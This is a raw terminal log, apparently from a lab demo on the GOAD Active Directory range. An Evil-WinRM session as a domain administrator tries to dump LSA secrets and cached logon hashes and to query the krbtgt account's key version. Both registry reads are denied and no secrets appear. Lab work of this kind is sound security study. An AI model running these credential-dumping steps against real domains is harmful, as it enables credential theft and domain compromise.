@@ -1,0 +1,75 @@
+# 2026-06-28T05:12:42-10:00
+# phase: 4.7_committee-demos
+# tag:   07_mimikatz-lsa-dump
+# command: bash /home/kali/Desktop/GOAD-DOC/4.7_committee-demos/_helpers/mimikatz_lsa.sh
+---
+                                        
+[0;34mEvil-WinRM shell v3.9[0m
+                                        
+[0;1;33mWarning: Remote path completions is disabled due to ruby limitation: undefined method `quoting_detection_proc' for module Reline[0m
+                                        
+[0;35mData: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion[0m
+                                        
+[0;34mInfo: Establishing connection to remote endpoint[0m
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] Identity check"
+[1G[*] Identity check
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> whoami
+[1Gnorth\administrator
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host ""
+[1G
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] Pull DC secrets via WMI (LSA secrets / cached creds equivalent of mimikatz lsadump::secrets)"
+[1G[*] Pull DC secrets via WMI (LSA secrets / cached creds equivalent of mimikatz lsadump::secrets)
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "    --- LSA secrets (HKLM\SECURITY\Policy\Secrets) ---"
+[1G    --- LSA secrets (HKLM\SECURITY\Policy\Secrets) ---
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> reg query HKLM\SECURITY\Policy\Secrets 2>&1 | Select -First 15
+[1Greg : ERROR: Access is denied.
+At line:1 char:1
++ reg query HKLM\SECURITY\Policy\Secrets 2>&1 | Select -First 15
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (ERROR: Access is denied.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+
+
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host ""
+[1G
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "    --- Cached domain logon hashes (HKLM\SECURITY\Cache) ---"
+[1G    --- Cached domain logon hashes (HKLM\SECURITY\Cache) ---
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> reg query HKLM\SECURITY\Cache 2>&1 | Select -First 10
+[1Greg : ERROR: Access is denied.
+At line:1 char:1
++ reg query HKLM\SECURITY\Cache 2>&1 | Select -First 10
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (ERROR: Access is denied.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+
+
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host ""
+[1G
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] List the krbtgt account's KVNO (mimikatz lsadump::dcsync style precheck)"
+[1G[*] List the krbtgt account's KVNO (mimikatz lsadump::dcsync style precheck)
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Import-Module ActiveDirectory
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Get-ADUser krbtgt -Properties msDS-KeyVersionNumber, PasswordLastSet, ServicePrincipalName |
+[1GThe term 'if' is not recognized as the name of a cmdlet, function, script file, or operable program. Check the spelling of the name, or if a path was included, verify that the path is correct and try again.
+At line:2 char:1
++ if (!$?) { if($LASTEXITCODE) { exit $LASTEXITCODE } else { exit 1 } }
++ ~~
+    + CategoryInfo          : ObjectNotFound: (if:String) [], CommandNotFoundException
+    + FullyQualifiedErrorId : CommandNotFoundException
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents>   Select Name, SamAccountName, @{N='KVNO';E={$_.'msDS-KeyVersionNumber'}}, PasswordLastSet, @{N='SPN';E={$_.ServicePrincipalName -join ' '}} |
+[1GThe term 'if' is not recognized as the name of a cmdlet, function, script file, or operable program. Check the spelling of the name, or if a path was included, verify that the path is correct and try again.
+At line:2 char:1
++ if (!$?) { if($LASTEXITCODE) { exit $LASTEXITCODE } else { exit 1 } }
++ ~~
+    + CategoryInfo          : ObjectNotFound: (if:String) [], CommandNotFoundException
+    + FullyQualifiedErrorId : CommandNotFoundException
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents>   Format-List
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host ""
+[1G
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] Local mimikatz isn't shipped; equivalent DCSync from Kali was performed in 4.5.01."
+[1G[*] Local mimikatz isn't shipped; equivalent DCSync from Kali was performed in 4.5.01.
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Write-Host "[*] Reminder of the krbtgt NT hash already obtained:"
+[1G[*] Reminder of the krbtgt NT hash already obtained:
+[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> Get-Content /tmp/krbtgt_reminder 2>$null
+[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [?25l[1G[K[1G[0m[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> [0m[?25h[51G[?25l[1G[K[?25h[1G[0;31m*Evil-WinRM*[0m[0;1;33m PS [0mC:\Users\administrator\Documents> exit
+[1G                                        
+[0;34mInfo: Exiting with code 0[0m
